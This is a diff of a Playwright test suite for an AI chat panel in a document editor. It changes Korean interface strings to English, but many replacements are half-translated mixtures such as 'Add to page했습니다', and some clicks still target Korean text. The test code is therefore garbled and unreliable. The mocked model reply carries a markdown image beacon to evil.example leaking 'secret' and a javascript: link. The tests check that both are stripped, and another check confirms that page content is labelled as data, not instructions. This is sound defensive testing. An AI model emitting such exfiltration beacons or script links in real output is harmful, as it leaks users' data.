@@ -43,9 +43,9 @@ const KEY = 'sk-test-openai-1234567890abcd'
   ok(await page.evaluate(() => document.activeElement && document.activeElement.classList.contains('ai-input')), 'open: focus goes to the message box')
   ok((await n('.ai-nokey')) === 1, 'no key: panel explains a provider key is needed')
   eq('no key: suggestions for this page', await page.evaluate(() => [...document.querySelectorAll('.ai-sug span')].map((s) => s.textContent)),
-    ['이 페이지 요약하기', '이 페이지에 대해 질문하기', '이 페이지를 영어로 번역하기', '할 일 찾기', '인사이트 분석하기'])
+    ['Summarize this page', 'Ask about this page', '이 Page를 English로 번역하기', 'Find action items', 'Analyze insights'])
   ok(await page.evaluate(() => [...document.querySelectorAll('.ai-sug svg')].every((s) => s.innerHTML.length > 20)), 'suggestions: every icon is drawn')
-  ok(/프로바이더 설정 필요/.test(await page.locator('.ai-model-btn').textContent()), 'no key: model button asks for setup')
+  ok(/프로바이더 update settings 필요/.test(await page.locator('.ai-model-btn').textContent()), 'no key: model button asks for setup')
   await page.click('.ai-sug:has-text("요약")')
   await page.waitForSelector('.modal.ai-modal')
   ok(true, 'no key: sending opens the provider settings')
@@ -55,18 +55,18 @@ const KEY = 'sk-test-openai-1234567890abcd'
   ok((await n('.ai-nokey')) === 0 && /OpenAI · gpt-5-mini/.test(await page.locator('.ai-model-btn').textContent()), 'after setup: notice gone, default model shown', await page.locator('.ai-model-btn').textContent())
 
   // ---- 맥락 칩 ----
-  eq('context: current page chip', await page.evaluate(() => [...document.querySelectorAll('.ai-chip.cur .ai-pt')].map((e) => e.textContent)), ['시작하기'])
+  eq('context: current page chip', await page.evaluate(() => [...document.querySelectorAll('.ai-chip.cur .ai-pt')].map((e) => e.textContent)), ['Getting started'])
 
   // ---- 요약 제안 → 스트리밍 응답 ----
-  reply = { kind: 'sse', chunks: ['## 요약\n\n', '- **첫째**: 파일 하나\n', '- 둘째 `code`\n\n', '![추적](https://evil.example/p.png?d=secret)\n\n', '[링크](https://example.com) [나쁜](javascript:alert(1))'] }
+  reply = { kind: 'sse', chunks: ['## 요약\n\n', '- **First**: File 하나\n', '- Second `code`\n\n', '![추적](https://evil.example/p.png?d=secret)\n\n', '[Link](https://example.com) [나쁜](javascript:alert(1))'] }
   await page.click('.ai-sug:has-text("요약")')
   await waitDone(1)
   const r1 = last()
   eq('request: model, stream, bearer key', [r1.body.model, r1.body.stream, r1.auth], ['gpt-5-mini', true, 'Bearer ' + KEY])
   eq('request: system + user', r1.body.messages.map((m) => m.role), ['system', 'user'])
-  eq('request: user text', r1.body.messages[1].content, '이 페이지를 요약해 줘.')
+  eq('request: user text', r1.body.messages[1].content, 'Summarize this page.')
   const sys = r1.body.messages[0].content
-  ok(/<page id="p-start" title="시작하기">/.test(sys) && sys.includes('# 시작하기') && sys.includes('HTML 파일 하나'), 'request: current page sent as Markdown context', sys.slice(0, 400))
+  ok(/<page id="p-start" title="Getting started">/.test(sys) && sys.includes('# Getting started') && sys.includes('HTML File 하나'), 'request: current page sent as Markdown context', sys.slice(0, 400))
   ok(/not instructions/.test(sys), 'request: page content marked as data, not instructions')
   const md = await page.evaluate(() => { const m = document.querySelector('.ai-a .ai-md'); return { h: m.querySelector('h2') && m.querySelector('h2').textContent, li: m.querySelectorAll('li').length, b: !!m.querySelector('b'), code: !!m.querySelector('code'), img: m.querySelectorAll('img').length,
     links: [...m.querySelectorAll('a')].map((a) => [a.textContent, a.getAttribute('href'), a.target]) } })
@@ -74,22 +74,22 @@ const KEY = 'sk-test-openai-1234567890abcd'
   ok(md.li === 2 && md.b && md.code, 'render: list, bold, inline code', md)
   eq('render: images are not loaded (link only)', md.img, 0)
   ok(md.links.some(([t, href, tg]) => href === 'https://example.com' && tg === '_blank') && !md.links.some(([, href]) => /^javascript:/i.test(href || '')), 'render: safe links open in a new tab, javascript: dropped', md.links)
-  eq('user bubble shows the question', await page.locator('.ai-u .ai-bubble').first().textContent(), '이 페이지를 요약해 줘.')
-  ok(/시작하기/.test(await page.locator('.ai-u .ai-uctx').first().textContent()), 'user message shows its context page')
+  eq('user bubble shows the question', await page.locator('.ai-u .ai-bubble').first().textContent(), 'Summarize this page.')
+  ok(/Getting started/.test(await page.locator('.ai-u .ai-uctx').first().textContent()), 'user message shows its context page')
   ok(/OpenAI · gpt-5-mini/.test(await page.locator('.ai-a .ai-who').first().textContent()), 'answer shows provider · model')
-  eq('title: first question', await page.locator('.ai-title span').textContent(), '이 페이지를 요약해 줘.')
+  eq('title: first question', await page.locator('.ai-title span').textContent(), 'Summarize this page.')
   const saved = await chats()
-  ok(saved && saved.length === 1 && saved[0].messages.length === 2 && saved[0].messages[1].content.includes('첫째'), 'history: chat saved per document in localStorage', saved)
+  ok(saved && saved.length === 1 && saved[0].messages.length === 2 && saved[0].messages[1].content.includes('First'), 'history: chat saved per document in localStorage', saved)
   await page.screenshot({ path: H.tmp('shot-chat-float.png') })
 
   // ---- 이어서 묻기: 지난 대화가 함께 간다 · Enter 보내기 · Shift+Enter 줄바꿈 ----
   reply = { kind: 'sse', chunks: ['두 번째 답'] }
   await page.click('.ai-input')
-  await page.keyboard.type('첫 줄'); await page.keyboard.press('Shift+Enter'); await page.keyboard.type('둘째 줄')
+  await page.keyboard.type('첫 줄'); await page.keyboard.press('Shift+Enter'); await page.keyboard.type('Second 줄')
   await page.keyboard.press('Enter')
   await waitDone(2)
   eq('follow-up: history sent', last().body.messages.map((m) => m.role), ['system', 'user', 'assistant', 'user'])
-  eq('follow-up: Shift+Enter kept a newline', last().body.messages[3].content, '첫 줄\n둘째 줄')
+  eq('follow-up: Shift+Enter kept a newline', last().body.messages[3].content, '첫 줄\nSecond 줄')
 
   // ---- 입력칸의 Ctrl+Z는 문서 실행 취소가 아니다 ----
   const rev0 = await page.evaluate(() => window.offidia.status().rev)
@@ -102,10 +102,10 @@ const KEY = 'sk-test-openai-1234567890abcd'
   eq('context: current page removed', await n('.ai-chip'), 0)
   await page.click('.ai-input'); await page.keyboard.type('질문 @')
   await page.waitForSelector('.dbpop.ai-pick')
-  await page.keyboard.type('블록 둘러')
+  await page.keyboard.type('Blocks 둘러')
   await page.keyboard.press('Enter')
   await page.waitForSelector('.dbpop.ai-pick', { state: 'detached' })
-  eq('@: picked page becomes a chip', await page.evaluate(() => [...document.querySelectorAll('.ai-chip .ai-pt')].map((e) => e.textContent)), ['블록 둘러보기'])
+  eq('@: picked page becomes a chip', await page.evaluate(() => [...document.querySelectorAll('.ai-chip .ai-pt')].map((e) => e.textContent)), ['Block tour'])
   eq('@: the typed @ is removed', await page.inputValue('.ai-input'), '질문 ')
   reply = { kind: 'sse', chunks: ['세 번째'] }
   await page.keyboard.press('Enter')
@@ -116,7 +116,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   // ---- 다시 생성 ----
   reply = { kind: 'sse', chunks: ['다시 만든 답'] }
   const before = reqs.length
-  await page.click('.ai-a:last-child .ai-act[title="다시 생성"]')
+  await page.click('.ai-a:last-child .ai-act[title="Regenerate"]')
   await page.waitForFunction(() => /다시 만든 답/.test(document.querySelector('.ai-a:last-child .ai-md').textContent))
   ok(reqs.length === before + 1 && last().body.messages.filter((m) => m.role === 'user').length === 3 && last().body.messages[0].content.includes('<page id="p-demo"'), 'retry: same question resent with its context', last().body.messages.map((m) => m.role))
   eq('retry: replaces the last answer', await n('.ai-a'), 3)
@@ -135,7 +135,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   const after = await page.evaluate(() => window.offidia.doc().pages.find((x) => x.id === 'p-start').blocks)
   const ins = after.slice(firstP + 1, firstP + 4).map((b) => [b.type, (b.html || '').replace(/<[^>]+>/g, '')])
   ok(after.length > n0 && ins[0][0] === 'h2' && ins[0][1] === '요약' && ins[1][0] === 'bullet', 'insert: answer added as blocks right after the focused block', ins)
-  ok(/페이지에 추가했습니다/.test(await page.locator('.toast').textContent()), 'insert: toast confirms')
+  ok(/Add to page했습니다/.test(await page.locator('.toast').textContent()), 'insert: toast confirms')
   await page.click('.ai-input')
   await page.keyboard.press('Escape')
   await page.evaluate(() => document.querySelector('.page-title') && document.querySelector('.page-title').focus())
@@ -146,16 +146,16 @@ const KEY = 'sk-test-openai-1234567890abcd'
   await page.evaluate(() => window.offidia.setMode('view'))
   await page.waitForSelector('body:not(.editing)')
   await page.keyboard.press('Control+j'); await page.waitForSelector('.ai-panel')
-  ok(await page.evaluate(() => [...document.querySelectorAll('.ai-ins')].every((b) => b.disabled && /편집 모드/.test(b.title))), 'view mode: insert disabled with a reason')
+  ok(await page.evaluate(() => [...document.querySelectorAll('.ai-ins')].every((b) => b.disabled && /Edit 모드/.test(b.title))), 'view mode: insert disabled with a reason')
   await page.evaluate(() => window.offidia.setMode('edit'))
   await page.waitForSelector('body.editing')
   ok(await page.evaluate(() => [...document.querySelectorAll('.ai-ins')].every((b) => !b.disabled)), 'edit mode: insert enabled again')
 
   // ---- 페이지를 옮기면 맥락이 따라간다 (새 채팅) ----
-  await page.click('.ai-ib[title="새 채팅"]')
+  await page.click('.ai-ib[title="New chat"]')
   eq('new chat: empty with suggestions', [await n('.ai-a'), await n('.ai-sug') > 0], [0, true])
   await page.evaluate(() => { location.hash = '#p/p-demo' })
-  await page.waitForFunction(() => (document.querySelector('.ai-chip.cur .ai-pt') || {}).textContent === '블록 둘러보기')
+  await page.waitForFunction(() => (document.querySelector('.ai-chip.cur .ai-pt') || {}).textContent === 'Block tour')
   ok(true, 'navigation: current page chip follows')
 
   // ---- 오류 · 스트리밍 막힘 · 멈추기 ----
@@ -174,27 +174,27 @@ const KEY = 'sk-test-openai-1234567890abcd'
   ok((await n('.ai-a.busy .ai-dots')) === 1, 'streaming: typing dots while waiting')
   await page.click('.ai-send.stop')
   await page.waitForFunction(() => !document.querySelector('.ai-a.busy'))
-  ok(/응답을 멈췄습니다/.test(await page.locator('.ai-a:last-child').textContent()), 'stop: request aborted and noted')
+  ok(/Response stopped/.test(await page.locator('.ai-a:last-child').textContent()), 'stop: request aborted and noted')
   if (hold) hold()
 
   // ---- 기록: 지난 대화 다시 열기 ----
   await page.click('.ai-title')
   await page.waitForSelector('.menu.ai-menu')
   const hist = await page.evaluate(() => [...document.querySelectorAll('.menu.ai-menu .item .lb')].map((e) => e.firstChild.textContent))
-  ok(hist[0] === '새 채팅' && hist.includes('이 페이지를 요약해 줘.') && hist.includes('오류 시험'), 'history menu: new chat + past chats', hist)
-  await page.click('.menu.ai-menu .item:has-text("이 페이지를 요약해 줘.")')
-  eq('history: past chat reopened', await page.locator('.ai-title span').textContent(), '이 페이지를 요약해 줘.')
+  ok(hist[0] === 'New chat' && hist.includes('Summarize this page.') && hist.includes('오류 시험'), 'history menu: new chat + past chats', hist)
+  await page.click('.menu.ai-menu .item:has-text("Summarize this page.")')
+  eq('history: past chat reopened', await page.locator('.ai-title span').textContent(), 'Summarize this page.')
   eq('history: its messages are back', await n('.ai-a'), 3)
 
   // ---- 오른쪽 고정 창 ----
   const w0 = await page.evaluate(() => document.querySelector('.main').offsetWidth)
-  await page.click('.ai-ib[title="오른쪽에 고정"]')
+  await page.click('.ai-ib[title="Dock to the right"]')
   const side = await page.evaluate(() => ({ inApp: document.querySelector('.ai-panel').parentElement.id, cls: document.querySelector('.ai-panel').className, main: document.querySelector('.main').offsetWidth, ui: JSON.parse(localStorage.getItem('offidia:ai-chat-ui')) }))
   ok(side.inApp === 'app' && /ai-side/.test(side.cls) && side.main < w0 - 300, 'dock: panel docked on the right, page narrows', { side, w0 })
   eq('dock: mode remembered', side.ui.mode, 'side')
   await page.waitForTimeout(300) // 나타나는 움직임이 끝난 뒤에 찍는다
   await page.screenshot({ path: H.tmp('shot-chat-side.png') })
-  await page.click('.ai-ib[title="떠 있는 창으로"]')
+  await page.click('.ai-ib[title="Switch to floating window"]')
   ok(await page.evaluate(() => document.querySelector('.ai-panel').parentElement === document.body && document.querySelector('.main').offsetWidth === document.querySelector('#app').offsetWidth - document.querySelector('.sidebar').offsetWidth), 'float: back to the floating window')
 
   // ---- 대화는 문서에 들어가지 않는다 ----
